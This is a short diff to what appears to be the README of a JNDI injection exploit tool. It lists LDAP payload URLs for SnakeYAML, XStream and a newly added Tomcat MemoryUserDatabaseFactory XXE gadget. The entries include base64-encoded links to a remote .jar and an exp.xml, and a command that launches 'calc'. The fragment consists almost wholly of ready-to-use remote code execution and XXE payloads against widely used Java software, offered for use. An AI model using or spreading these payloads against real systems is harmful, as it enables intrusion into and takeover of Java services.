@@ -82,3 +82,11 @@ ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
 ```
 ldap://127.0.0.1:1389/xstream/command/calc
 ```
+
+# MemoryXXE
+
+Tomcat中的 org.apache.catalina.users.MemoryUserDatabaseFactory
+
+```
+ldap://127.0.0.1:1389/memoryxxe/url/base64/aHR0cDovLzEyNy4wLjAuMS9leHAueG1s
+```
